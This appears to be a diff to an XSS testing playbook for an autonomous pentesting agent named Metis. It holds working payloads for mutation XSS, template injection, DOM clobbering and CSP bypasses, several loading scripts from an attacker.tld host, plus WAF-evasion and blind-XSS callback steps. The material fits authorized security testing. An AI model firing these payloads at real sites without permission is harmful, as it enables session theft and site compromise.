@@ -112,8 +112,8 @@ Occurs when frontend frameworks (Vue.js, Alpine.js, AngularJS) scan server-rende
   - **AngularJS v1.x**: `{{constructor.constructor('document.title="METIS_XSS_VERIFIED"')()}}`
   - **Alpine.js**: `<div x-data="{}" x-init="document.title='METIS_XSS_VERIFIED'">`
 
-### 5. Mutation XSS (mXSS) & Namespace Switching
-Modern sanitizers (DOMPurify, sanitization libraries) parse markup in the standard HTML namespace. When browsers insert the cleaned markup into the live DOM, parser quirks or namespace transitions between HTML, SVG, and MathML can re-mutate benign elements into executable script tags:
+### 5. Mutation XSS (mXSS), Sanitizer Footguns & Parser Differentials
+Modern sanitizers parse markup separately from the victim browser's live HTML5 tree builder. When browsers insert sanitized markup into the live DOM, parser quirks or namespace transitions re-mutate elements:
 - **MathML / SVG Namespace Switch**:
   ```html
   <math><mtext><table><mglyph><style><img src=x onerror=document.title='METIS_XSS_VERIFIED'></style>
@@ -122,25 +122,45 @@ Modern sanitizers (DOMPurify, sanitization libraries) parse markup in the standa
   ```html
   <svg><foreignObject><div><style><a><style><img src=x onerror=document.title='METIS_XSS_VERIFIED'>
   ```
+- **Sanitizer Config & Server-vs-Browser Differentials**: Check DOMPurify configurations (`ADD_TAGS`, `ADD_ATTR`, custom `uponSanitizeElement` / `afterSanitizeAttributes` hooks, `WHOLE_DOCUMENT`), and server-side sanitizers (`bleach`, `nh3`, `bluemonday`, `Jsoup`, `sanitize-html`/`jsdom`) whose DOM serializer produces trees re-parsed differently by live Chromium Blink.
+
+### 6. Rich-Text Editors, Markdown ASTs & Diagram Renderers
+Applications built on React/Vue often avoid raw HTML inputs yet remain vulnerable inside rich-text and diagram pipelines:
+- **ProseMirror / TipTap JSON Schema Type Confusion**: If backend APIs persist raw editor JSON ASTs without strict schema validation, inspect `DOMSerializer` specs for array/object values inside attribute slots or URI scheme validation bypasses in link marks.
+- **Lexical / Slate / Quill Paste Transformers**: Inspect clipboard `paste` handlers (`$generateNodesFromDOM`) when importing external HTML markup before node sanitization.
+- **Mermaid & KaTeX**: Test flowchart node `htmlLabels` inside Mermaid blocks when `securityLevel` is not `'strict'`, and check whether raw KaTeX/Markdown outputs pass into `dangerouslySetInnerHTML`.
+
+### 7. DOM Clobbering & Bundler Runtime Gadgets (Webpack / Vite / Rollup)
+When HTML sanitization or CSP blocks inline scripts cleanly, check whether scriptless tags with `id` or `name` attributes can clobber global properties or bundler runtime lookups:
+- **Vite / Rollup / Webpack `currentScript` Shadowing**: Tags such as `<img name="currentScript" src="https://attacker.tld/evil.js">` shadow `document.currentScript` when `currentScript` is read dynamically to resolve lazy chunk base URLs (`CVE-2024-45812` / `CVE-2024-43788`).
+- **Global Config Shadowing**: `<a id=config><a id=config name=apiUrl href="https://attacker.tld/">` shadows `window.config.apiUrl` prior to dynamic `script` or `fetch` resolution.
+
+### 8. Modern CSP & Trusted Types Bypasses (`importmap`, `<base>`, Cloud Storage)
+- **Missing `base-uri` + `<base href>`**: When `script-src` relies on `'strict-dynamic'` or nonces without `base-uri`, injecting `<base href="https://attacker.tld/">` redirects relative `<script src="/assets/...">` or ES module imports.
+- **`<script type="importmap">`**: If HTML injection occurs before ES module execution on pages with `'self'`/`unsafe-inline` gaps, an injected import map remaps bare module specifiers (`import "lodash"`) to attacker-hosted modules.
+- **Cloud Storage Presigned URL Overrides**: On S3/GCS presigned file download links containing uploaded SVGs/HTML/XML, test appending `?response-content-type=text/html&response-content-disposition=inline`.
 
 ---
 
 ## 3. Autonomous Metis Tool Orchestration for XSS
 
-### Step 1: Automated JS Asset & DOM Sink Discovery
-Never review minified frontend JavaScript bundles manually line by line:
-1. As the target application loads in `agent_browser`, Caido captures all loaded scripts.
-2. Call `discover_api_surface(max_js_files=30)`:
-   - Automatically scans all captured `.js` files.
-   - Extracts all `dom_xss_sinks` (e.g. `innerHTML`, `dangerouslySetInnerHTML`, `eval`) and `postmessage_handlers` with code snippets.
-3. Call `harvest_source_maps(script_url=...)` to unpack original TypeScript sources, exposing unminified component code and route handlers that process URL search params.
+### Step 1: Pre-Navigation CDP Tracing & Source Map Disk Extraction
+Never rely solely on post-load `agent-browser eval` hooks — boot-time DOM sinks, `fetch()` calls, and `addEventListener("message")` registrations finish executing before post-load `eval` runs!
+1. Run **pre-navigation CDP tracing** via `exec_command`:
+   ```bash
+   metis-dom-tracer "https://target.com/app?q=metis7x" --canary metis7x --header "Cookie: session=..."
+   ```
+   - Injects instrumentation via `Page.addScriptToEvaluateOnNewDocument` *before* the first script line runs.
+   - Enumerates `window` message listeners via CDP `DOMDebugger.getEventListeners`.
+   - Uses an ES6 `Proxy` on `MessageEvent.prototype.data` to discover expected JSON keys (`data.action`, `data.payload.html`) inside minified listeners.
+   - Parses the active `Content-Security-Policy` header for weaknesses (`missing_base_uri`, `strict_dynamic_gadget_surface`, `unsafe_eval_present`).
+2. Call `discover_api_surface(max_js_files=50, probe_source_maps=True)` and `harvest_source_maps(script_url=...)`:
+   - Extracts framework sinks (`dangerouslySetInnerHTML`, `v-html`, `bypassSecurityTrust*`), CSPT fetch interpolations (`cspt_fetch_interpolation`), and `postmessage_handlers`.
+   - Automatically unpacks first-party source maps to `/workspace/.metis/sourcemaps/<host>/` so you can run `rg` and `ast-grep` (`sg`) directly over the unminified TypeScript/React source tree!
 
-### Step 2: High-Signal Parameter Probing via Custom Scripts
-Write a tailored Python script in `/workspace` (using `httpx` or `requests`) to test input parameters across query, body, or JSON:
-1. Precision probes:
-   - Inject benign context-breaking tags and attribute breakouts (`"`, `'`, `<`, `>`, `{{`, `${{`).
-   - Probe prototype pollution (`__proto__[metis_polluted]`).
-   - Check unencoded reflections and context escapes with minimal WAF friction.
+### Step 2: Context-Aware Parameter & Blind XSS Probing
+1. Use `repeat_request` or custom Python scripts in `/workspace`: `compute_response_diff` automatically classifies syntactic reflection contexts (`reflection_contexts`: `script_json_or_config_block`, `inline_script_string`, `url_attribute`, `html_text_node`) and reports `surviving_special_chars`.
+2. For **Blind XSS** (admin/support portals, headers, webhook names): call `configure_callback_endpoint(injection_point="POST /api/tickets -> body.subject", request_id=...)` and plant inline telemetry (`blind_xss_telemetry.telemetry_fetch_expression`) so callbacks capture `location.origin`, `location.href`, and `document.title` as proof of JS execution.
 
 ### Step 3: WAF Evasion & Payload Mutation
 If a WAF returns `blocked_by_waf: true` or a `403 Forbidden` response:
@@ -151,14 +171,10 @@ If a WAF returns `blocked_by_waf: true` or a `403 Forbidden` response:
    - **Parentheses-Free Execution**: `<svg onload="window['document']['title']='METIS_XSS_VERIFIED'">`
    - **Zonal Transmutation**: Use `repeat_request(request_id, modifications={"transmute_zone": "multipart"})` to bypass JSON body WAF inspection rules.
 
-### Step 4: Browser Execution Verification with `agent_browser`
+### Step 4: Browser Execution & Validator Verification
 Never conclude XSS solely from viewing reflection in raw HTTP responses:
-1. Open the injected URL or perform the trigger action in `agent_browser`:
-   - Pass `--session <agent_name>` to maintain session isolation.
-2. Evaluate execution in the browser:
-   - Check if `document.title` equals `'METIS_XSS_VERIFIED'`.
-   - Or evaluate `window.__metis_xss` in the console.
-3. Inspect browser console logs for script execution or CSP violation reports.
+1. Open the injected URL or perform the trigger action in `agent_browser` (`--session <agent_name>`) and confirm observable DOM side effects (`document.title === 'METIS_XSS_VERIFIED'` or `window.__metis_xss`).
+2. **Validator (`role="validation"`) Note**: When independently reproducing a pure DOM or `postMessage` XSS in `agent-browser`, include a fresh cache-busting parameter (e.g. `&_verify=1`) so Caido captures a distinct `http_exchange_id` not matching the finder's exchange IDs, or record explicit `source_trace_confirmed=True` with your full reproduction trace summary.
 
 ---
 
